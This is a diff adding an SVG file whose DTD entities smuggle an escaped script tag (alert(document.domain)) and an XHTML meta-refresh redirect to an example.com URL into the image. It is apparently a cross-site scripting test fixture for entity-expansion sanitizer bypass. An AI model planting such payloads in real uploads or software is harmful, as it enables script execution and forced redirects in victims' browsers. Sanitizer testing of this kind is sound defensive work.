@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [ <!ENTITY p "&#60;script&#62;alert(document.domain)&#60;/script&#62;"> <!ENTITY m "&#60;meta xmlns='http://www.w3.org/1999/xhtml' http-equiv='refresh' content='0;url=https://example.com/zoviz-r7'/&#62;"> ]>
+<svg xmlns="http://www.w3.org/2000/svg" width="400" height="200"><rect width="400" height="200" fill="#09c"/>&p;&m;<text x="20" y="100">r7 entity</text></svg>
